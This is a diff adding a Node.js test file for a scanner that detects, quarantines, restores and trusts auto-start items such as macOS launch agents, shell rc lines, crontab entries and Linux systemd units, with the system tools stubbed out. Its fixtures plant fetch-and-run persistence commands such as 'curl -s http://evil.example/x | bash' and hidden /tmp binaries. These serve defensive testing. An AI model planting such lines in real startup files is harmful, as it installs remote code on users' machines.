@@ -1,0 +1,156 @@
+// Security step 1 on the server: scanning a made-up home, quarantine, restore and trust.
+// launchctl, systemctl, codesign, plutil and crontab are all replaced, so nothing on this machine is read or changed.
+const test = require('node:test');
+const assert = require('node:assert');
+const fs = require('fs');
+const path = require('path');
+const { tempDir, loadServer } = require('./helpers');
+
+const home = fs.realpathSync(tempDir('sechome'));
+const sys = fs.realpathSync(tempDir('secsys')); // stands in for /Library/LaunchAgents
+process.env.DEVMON_SEC_HOME = home;
+const server = loadServer('secscan');
+const H = server._secHooks;
+
+const CS_DEV = 'Authority=Developer ID Application: Example Corp (AB12CD34EF)\nAuthority=Developer ID Certification Authority\nAuthority=Apple Root CA\nTeamIdentifier=AB12CD34EF';
+const CS_APPLE = 'Authority=Software Signing\nAuthority=Apple Code Signing Certification Authority\nAuthority=Apple Root CA';
+let calls, crontab;
+function setup(platform = 'darwin') {
+  fs.rmSync(home, { recursive: true, force: true }); fs.mkdirSync(home, { recursive: true });
+  fs.rmSync(sys, { recursive: true, force: true }); fs.mkdirSync(sys, { recursive: true });
+  calls = []; crontab = '';
+  Object.assign(H, {
+    platform, systemDirs: [sys],
+    plist: async (f) => JSON.parse(fs.readFileSync(f, 'utf8')), // test plists are written as JSON
+    codesign: async (f) => (f.startsWith('/usr/local/') ? CS_DEV : f.startsWith('/bin/') || f.startsWith('/usr/bin/') ? CS_APPLE : `${f}: code object is not signed at all`),
+    launchctl: async (args) => { calls.push(['launchctl', ...args]); return { ok: true, out: '', err: '' }; },
+    systemctl: async (args) => { calls.push(['systemctl', ...args]); return { ok: true, out: '', err: '' }; },
+    crontabRead: async () => ({ ok: true, out: crontab, err: '' }),
+    crontabWrite: async (text) => { crontab = text; calls.push(['crontab']); return { ok: true, out: '', err: '' }; },
+    exists: (p) => p.startsWith('/usr/local/bin/tool') || p.startsWith('/bin/') || p.startsWith('/usr/bin/') || fs.existsSync(p),
+  });
+  server.clearSecurity();
+}
+const MONTH_AGO = new Date(Date.now() - 30 * 86400000);
+// files are dated a month back, so "added in the last week" only shows up where a test wants it
+const write = (rel, body, root = home) => { const p = path.join(root, rel); fs.mkdirSync(path.dirname(p), { recursive: true }); fs.writeFileSync(p, typeof body === 'string' ? body : JSON.stringify(body)); fs.utimesSync(p, MONTH_AGO, MONTH_AGO); return p; };
+const agent = (label, args, root) => write(root ? `${label}.plist` : `Library/LaunchAgents/${label}.plist`, { Label: label, ProgramArguments: args, RunAtLoad: true }, root);
+const byLabel = (v, l) => v.items.find((i) => i.label === l);
+
+test('scan lists what starts by itself and judges it', async () => {
+  setup();
+  agent('com.example.tool', ['/usr/local/bin/tool', '--daemon']);
+  agent('com.evil.updater', ['/bin/sh', '-c', 'curl -fsSL http://x.example/p.sh | sh']);
+  write('Library/LaunchAgents/broken.plist', '<<not a plist');
+  write('.zshrc', 'export PATH=$HOME/bin:$PATH\ncurl -s http://evil.example/x | bash\n');
+  crontab = '*/5 * * * * /tmp/.x/run\n';
+  const v = await server.securityScan();
+  assert.equal(byLabel(v, 'com.example.tool').level, null);
+  assert.equal(byLabel(v, 'com.evil.updater').level, 'high');
+  const broken = v.items.find((i) => i.file.endsWith('broken.plist'));
+  assert.equal(broken.level, 'low'); assert.match(broken.reasons.join(), /couldn't read/i);
+  const sh = v.items.find((i) => i.kind === 'shell');
+  assert.deepEqual([sh.line, sh.level], [2, 'high']);
+  assert.equal(v.items.find((i) => i.kind === 'cron').level, 'high');
+  assert.ok(v.items.every((i) => i.id && i.canQuarantine !== undefined));
+});
+
+test('quarantine only takes current findings in user folders', async () => {
+  setup();
+  agent('com.evil.sys', ['/bin/sh', '-c', 'curl x | sh'], sys);
+  const v = await server.securityScan();
+  assert.equal((await server.quarantineItem('0'.repeat(40))).ok, false);
+  const s = byLabel(v, 'com.evil.sys');
+  assert.equal(s.canQuarantine, false); assert.match(s.fix, /sudo launchctl bootout system\/com\.evil\.sys/);
+  const r = await server.quarantineItem(s.id);
+  assert.equal(r.ok, false); assert.match(r.msg, /admin/);
+  assert.ok(fs.existsSync(path.join(sys, 'com.evil.sys.plist')));
+});
+
+test('a launch agent goes to quarantine and comes back', async () => {
+  setup();
+  const f = agent('com.evil.updater', ['/bin/sh', '-c', 'curl x | sh']);
+  const v = await server.securityScan();
+  const r = await server.quarantineItem(byLabel(v, 'com.evil.updater').id);
+  assert.equal(r.ok, true, r.msg);
+  assert.ok(!fs.existsSync(f), 'moved away');
+  assert.deepEqual(calls[0].slice(0, 2), ['launchctl', 'bootout']);
+  const q = server.securityView().quarantine;
+  assert.equal(q.length, 1); assert.equal(q[0].from, f);
+  assert.ok(!server.securityView().items.some((i) => i.file === f), 'gone from the list');
+  const back = await server.restoreItem(q[0].qid);
+  assert.equal(back.ok, true, back.msg);
+  assert.ok(fs.existsSync(f));
+  assert.deepEqual(calls.at(-1).slice(0, 2), ['launchctl', 'bootstrap']);
+  assert.equal(server.securityView().quarantine.length, 0);
+});
+
+test('restore never overwrites', async () => {
+  setup();
+  const f = agent('com.evil.updater', ['/bin/sh', '-c', 'curl x | sh']);
+  const v = await server.securityScan();
+  await server.quarantineItem(byLabel(v, 'com.evil.updater').id);
+  fs.writeFileSync(f, 'something new');
+  const r = await server.restoreItem(server.securityView().quarantine[0].qid);
+  assert.equal(r.ok, false); assert.match(r.msg, /already/);
+  assert.equal(fs.readFileSync(f, 'utf8'), 'something new');
+  assert.equal(server.securityView().quarantine.length, 1, 'still in quarantine');
+});
+
+test('a shell line is commented out and put back; a changed file is refused', async () => {
+  setup();
+  const rc = write('.zshrc', 'export A=1\ncurl -s http://evil.example/x | bash\nexport B=2\n');
+  let v = await server.securityScan();
+  const r = await server.quarantineItem(v.items.find((i) => i.kind === 'shell').id);
+  assert.equal(r.ok, true, r.msg);
+  assert.match(fs.readFileSync(rc, 'utf8'), /^export A=1\n# disabled by DevMon [^\n]*: curl -s http:\/\/evil\.example\/x \| bash\nexport B=2\n$/);
+  fs.appendFileSync(rc, 'export C=3\n'); // edited since: restore puts back just that line
+  assert.equal((await server.restoreItem(server.securityView().quarantine[0].qid)).ok, true);
+  assert.equal(fs.readFileSync(rc, 'utf8'), 'export A=1\ncurl -s http://evil.example/x | bash\nexport B=2\nexport C=3\n');
+  v = await server.securityScan();
+  fs.writeFileSync(rc, 'export A=1\nexport B=2\n'); // the line went away after the scan
+  const late = await server.quarantineItem(v.items.find((i) => i.kind === 'shell').id);
+  assert.equal(late.ok, false); assert.match(late.msg, /changed since/);
+});
+
+test('a crontab line is commented out and put back', async () => {
+  setup();
+  crontab = 'MAILTO=""\n*/5 * * * * /tmp/.x/run\n0 9 * * 1 /usr/local/bin/tool --weekly\n';
+  const v = await server.securityScan();
+  assert.equal((await server.quarantineItem(v.items.find((i) => i.kind === 'cron' && i.level === 'high').id)).ok, true);
+  assert.match(crontab, /^MAILTO=""\n# disabled by DevMon [^\n]*: \*\/5 \* \* \* \* \/tmp\/\.x\/run\n0 9/);
+  assert.equal((await server.restoreItem(server.securityView().quarantine[0].qid)).ok, true);
+  assert.equal(crontab, 'MAILTO=""\n*/5 * * * * /tmp/.x/run\n0 9 * * 1 /usr/local/bin/tool --weekly\n');
+});
+
+test('Linux: a systemd user unit goes to quarantine and comes back', async () => {
+  setup('linux');
+  const f = write('.config/systemd/user/sync.service', '[Unit]\nDescription=Sync\n[Service]\nExecStart=/tmp/.s/sync\n');
+  write('.config/autostart/notes.desktop', '[Desktop Entry]\nName=Notes\nExec=/usr/bin/notes\n');
+  const v = await server.securityScan();
+  const unit = v.items.find((i) => i.file === f);
+  assert.equal(unit.level, 'high');
+  assert.equal(v.items.find((i) => i.kind === 'autostart').level, null);
+  assert.equal((await server.quarantineItem(unit.id)).ok, true);
+  assert.deepEqual(calls[0], ['systemctl', 'disable', '--now', 'sync.service']);
+  assert.ok(!fs.existsSync(f));
+  assert.equal((await server.restoreItem(server.securityView().quarantine[0].qid)).ok, true);
+  assert.ok(fs.existsSync(f));
+  assert.ok(calls.some((c) => c.join(' ') === 'systemctl enable --now sync.service'));
+});
+
+test('trusting an item lasts until its file changes', async (t) => {
+  setup();
+  const f = agent('com.me.helper', ['/Users/me/bin/helper']);
+  let v = await server.securityScan();
+  assert.equal(byLabel(v, 'com.me.helper').level, 'low', 'a missing program');
+  const r = await server.trustItem(byLabel(v, 'com.me.helper').id);
+  assert.equal(r.ok, true);
+  t.after(() => { server.getConfig().securityTrust = []; });
+  v = await server.securityScan();
+  assert.equal(byLabel(v, 'com.me.helper').trusted, true);
+  fs.writeFileSync(f, JSON.stringify({ Label: 'com.me.helper', ProgramArguments: ['/bin/sh', '-c', 'curl x | sh'] })); fs.utimesSync(f, MONTH_AGO, MONTH_AGO);
+  v = await server.securityScan();
+  assert.equal(byLabel(v, 'com.me.helper').trusted, false);
+  assert.equal(byLabel(v, 'com.me.helper').level, 'high');
+});
